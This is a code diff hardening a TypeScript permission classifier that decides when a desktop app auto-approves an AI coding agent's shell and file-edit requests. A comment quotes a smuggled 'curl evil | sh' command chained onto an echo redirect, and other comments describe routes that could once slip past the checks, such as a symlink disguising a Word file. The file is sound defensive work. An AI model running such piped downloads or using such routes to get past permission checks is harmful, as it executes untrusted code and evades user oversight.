@@ -15,7 +15,8 @@ import { nativeFormatFor } from './doc-comments/doc-comments-dispatch';
 // could ride along ("curl evil | sh # > ~/.claude/topics/topic-x") and be auto-approved in
 // every mode. Now: ONE echo/printf of a plain quoted title, ONE redirect, nothing else, and
 // no shell metacharacters that could chain or substitute a second command.
-const TITLE_TEXT = String.raw`(?:"[^"$\x60\\\r\n]*"|'[^'\r\n]*'|[\w .,'-]+)`;
+// WHY words and spaces apart: with the space among the letters, a few thousand spaces could be split up in billions of ways.
+const TITLE_TEXT = String.raw`(?:"[^"$\x60\\\r\n]*"|'[^'\r\n]*'|[\w.,'-]+(?:[ ]+[\w.,'-]+)*)`;
 const TITLE_PATH = String.raw`(?:"[^"$\x60\r\n]*"|[^\s"'$\x60;&|<>(){}*?!\r\n]*)`;
 const TITLE_HOOK_RE = new RegExp(
   String.raw`^\s*(?:echo|printf)\s+${TITLE_TEXT}\s*>\s*${TITLE_PATH}\s*$`,
@@ -30,8 +31,12 @@ function isTitleHookCommand(cmd: string): boolean {
 }
 const CONFIG_FILE_RE = /\.(bashrc|bash_profile|zshrc|zprofile|profile|gitconfig|gitmodules|ripgreprc)\b|\.mcp\.json|\.claude\.json/;
 const PROTECTED_DIR_RE = /[/\\]\.git[/\\]|[/\\]\.claude[/\\]/;
-const CD_REDIRECT_RE = /\bcd\b.*[>]/;
-const CD_GIT_RE = /\bcd\b.*\bgit\b/;
+/** A line with `cd` in it and, later on that line, what `then` looks for. WHY only the first `cd` of a line: if anything follows any of them
+ *  it follows the first, and one pattern for both tried every `cd` against the rest of the line (40,000 of them froze the app). */
+const lineHasCdThen = (command: string, then: RegExp): boolean => command.split(/[\n\r\u2028\u2029]/).some((line) => {
+  const cd = /\bcd\b/.exec(line);
+  return cd !== null && then.test(line.slice(cd.index + 2));
+});
 
 type PermissionCategory =
   | 'titleHook'
@@ -52,8 +57,8 @@ function classifyPermission(toolName: string, toolInput?: Record<string, unknown
   // Compound cd patterns (Bash only) — check before path-based patterns
   // because a single command can match both (e.g., cd /tmp && echo > .git/config)
   if (toolName === 'Bash') {
-    if (CD_GIT_RE.test(cmd)) return 'compoundCdGit';
-    if (CD_REDIRECT_RE.test(cmd)) return 'compoundCdRedirect';
+    if (lineHasCdThen(cmd, /\bgit\b/)) return 'compoundCdGit';
+    if (lineHasCdThen(cmd, />/)) return 'compoundCdRedirect';
   }
 
   // Protected config files
@@ -65,96 +70,34 @@ function classifyPermission(toolName: string, toolInput?: Record<string, unknown
   return 'unknown';
 }
 
-/** Tools that need the user's OWN answer. Claude Code ignores a hook "allow"
- *  for them (measured on 2.1.281 for ExitPlanMode:
- *  tests/fixtures/plan-menu/cc-2.1.281-hook-allow-only-120x40.json — the menu
- *  stayed up), so auto-allowing one only hides the card while the question is
- *  still waiting in the terminal. */
+/** Tools that need the user's OWN answer. Claude Code ignores a hook "allow" for them (ExitPlanMode's menu
+ *  stays up; see tests/fixtures/plan-menu/), so auto-allowing only hides the card while the question waits. */
 const NEEDS_THE_USERS_OWN_ANSWER = new Set(['AskUserQuestion', 'ExitPlanMode']);
 
 /**
- * The Claude Code CLI's own live permission mode, as it names its values
- * (verified 2026-09-27 against the installed 2.1.283 binary's embedded Zod
- * schema and its own `--help`/documentation strings — see
- * youcoded/docs/cc-dependencies.md's "hook payload permission_mode field"
- * entry for the exact evidence, since no official published schema doc was
- * reachable from this session). This is Claude Code's OWN vocabulary, never
- * this app's `PermissionMode` (`shared/types.ts`: 'normal'|'auto-accept'|
- * 'plan'|'auto'|'bypass') — the two are related but not the same strings, and
- * this file must classify what actually rides on the wire, not what the
- * StatusBar chip is labelled.
- *
- * Modes that behave like Edit/Write already does for a real file write
- * (Claude Code auto-accepts a native file edit with no ask): `acceptEdits`
- * is the direct match; `bypassPermissions` is included for defensiveness
- * even though Claude Code's own engine already skips firing this hook at all
- * for an ordinary tool under bypass (see the "PermissionRequest hook
- * timeout" cc-dependencies.md entry), so this branch is normally moot for
- * that mode, not load-bearing. `dontAsk`/`auto` are deliberately EXCLUDED:
- * neither is documented as an unconditional file-edit auto-accept the way
- * `acceptEdits` is (`auto` is a model classifier that can still deny;
- * `dontAsk` denies anything not pre-approved rather than approving it) —
- * this list only grows to a mode independently confirmed to already
- * auto-accept a real Edit/Write with no ask.
+ * Claude Code's own live permission mode names (the hook payload's `permission_mode`; see
+ * docs/cc-dependencies.md), not this app's `PermissionMode`. These auto-accept a real Edit/Write with no
+ * ask. `bypassPermissions` is defensive: the hook does not normally fire there. `dontAsk` and `auto` are
+ * deliberately EXCLUDED: `auto` can still deny and `dontAsk` denies what is not pre-approved. Add a mode
+ * only once confirmed to already auto-accept Edit/Write.
  */
 const FRICTIONLESS_DOC_COMMENT_MODES = new Set(['acceptEdits', 'bypassPermissions']);
 
 /**
- * §5.2a of the doc-comments build design (decided option 1, Destin "fine w
- * A"): a comment mutation aimed at a plain-text/markdown/code file only ever
- * touches the inert `.youcoded/comments/<path>.json` sidecar (never the
- * source file's own bytes) — internal app metadata, the same posture the
- * native tool surface gives it (`permissionSubject: () => undefined`,
- * doc-comments-tools.ts). It is auto-approved UNCONDITIONALLY here (unlike
- * every other category in this file, which only fires under bypass mode and
- * needs an explicit Advanced Settings override): the design's own intent is
- * that this case never prompts in ANY mode, not just bypass.
+ * A comment change on a plain-text/markdown/code file only touches the inert
+ * `.youcoded/comments/<path>.json` sidecar, so it is auto-approved in EVERY mode.
  *
- * A Word/Excel target writes the file's own XML/note bytes directly — the
- * goal is "the same tier as Edit/Write": auto-approved only when Claude
- * Code's OWN live permission mode is one that already auto-accepts a native
- * file edit (`FRICTIONLESS_DOC_COMMENT_MODES`, above), and asked ordinarily
- * otherwise — `'plan'` explicitly falls through to the ordinary ask (Claude
- * Code's own no-execution-in-plan-mode posture), and so does `'default'`, an
- * unrecognized future mode string, or `permissionMode` being absent
- * altogether (the hook payload's own base schema marks this field
- * `.optional()` — a caller-vetted YES is required, never assumed).
- * `permissionMode` reaches this function from the SAME PermissionRequest
- * hook payload `toolName`/`toolInput` already come from (main.ts reads
- * `event.payload.permission_mode`) — no new IPC, no new hook registration:
- * relay-blocking.js already forwards the CLI's whole hook JSON verbatim, and
- * hook-relay.ts's `parseHookPayload` already keeps the whole parsed object
- * as `event.payload`, so this field was already flowing through unused.
+ * A Word/Excel target writes the file's own bytes: same tier as Edit/Write. Auto-approved only when Claude
+ * Code's live mode already auto-accepts a file edit (above); `plan`, `default`, an unknown mode or a missing
+ * `permissionMode` (optional in the hook payload) asks as usual.
  *
- * `serverId` (adversarial review 2026-09-27, finding #2) is THIS session's
- * own randomly-generated `mcpServers` config key
- * (`deployClaudeCodeDocCommentsMcp`), looked up by `event.sessionId` in
- * main.ts — never a fixed, module-level, publicly-guessable string. Passing
- * `undefined` (a session main.ts has no record of yet, e.g. a hook arriving
- * before the attach event landed) fails CLOSED: nothing is matched, and the
- * call falls through to the ordinary ask, same as any other unrecognized
- * tool.
+ * `serverId` is THIS session's randomly generated `mcpServers` key (deployClaudeCodeDocCommentsMcp), never a
+ * fixed, guessable string. `undefined` (no record of the session yet) matches nothing, so it asks.
  */
 /**
- * Review finding #5 (docs/active/reviews/2026-09-27-doc-comments-t9ab-
- * review.md): `nativeFormatFor(path)` decides purely from the caller's own
- * path string — a `.txt`-named symlink pointing at a real `.docx` extension-
- * matches as plain text, which used to hit the UNCONDITIONAL auto-approve
- * branch below no matter the permission mode. Resolving the symlink properly
- * would need this function to become async and filesystem-touching for the
- * first time on a hot, synchronous, pre-response hook path (`main.ts` calls
- * it inline, before answering a blocking hook) — a bigger change than this
- * finding's own LOW/informational severity justifies — and it still
- * couldn't follow a workspace-RELATIVE path, since this function has no cwd
- * to resolve one against (the hook payload's own `cwd` field could supply
- * one, but wiring that through is the same bigger change). The fail-safe
- * instead: an ABSOLUTE path that is ITSELF a symlink never gets a free ride
- * through EITHER branch below — it falls through to the ordinary ask rather
- * than guessing what it disguises. `lstatSync` (not `realpathSync`) is the
- * right call here: it inspects ONLY `path` itself, never follows anything,
- * so it can't itself hang on a broken or deeply-nested link chain — a single
- * bounded stat, fired at most once per PermissionRequest for one of these
- * six tools (not a hot loop).
+ * The file type is judged from the path string alone, so a symlink can disguise one: an ABSOLUTE path that
+ * is itself a symlink never auto-approves. `lstatSync` inspects only the path itself and follows nothing
+ * (this runs on a synchronous pre-response hook path). Relative paths are not checked: no cwd here.
  */
 function isPathItselfASymlink(path: string): boolean {
   if (!isAbsolute(path)) return false; // no cwd here to resolve a relative one against
